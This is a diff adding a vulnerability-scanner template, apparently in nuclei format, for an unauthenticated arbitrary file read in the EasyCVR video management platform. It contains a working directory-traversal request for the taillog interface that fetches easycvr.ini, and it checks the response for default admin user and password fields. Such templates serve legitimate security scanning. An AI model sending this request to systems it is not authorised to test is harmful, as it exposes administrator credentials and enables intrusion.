@@ -1,0 +1,48 @@
+id: easycvr-arbitrary-file-read
+name: EasyCVR Video Management - Arbitrary File Read
+author: s4e-io
+severity: high
+description: The EasyCVR-video management platform taillog interface has an arbitrary file read vulnerability. Unauthenticated attackers can use this vulnerability to read important system files (such as database configuration files, system configuration files), database configuration files, etc., which puts the website in an extremely insecure state.
+tags:
+- easycvr
+- unauth
+- lfi
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s?__biz=MzkyNDY3MTY3MA==&mid=2247486259&idx=1&sn=dd51ca8df3aa1533144b975b9bec3086
+info:
+  remediation: 'Ensure that the application does not allow directory traversal or access to sensitive files through web requests. Implement proper input validation and restrict access to critical files.
+
+    '
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'GET /taillog/oxsecl/..\easycvr.ini HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains_all(body, "default_admin_user", "default_admin_password")
+    - contains(content_type, "text/plain")
+    - status_code == 200
+  - type: dsl
+    condition: and
+    dsl:
+    - (contains(body_1, "<title>EasyCVR") && (status_code_1 == 200))
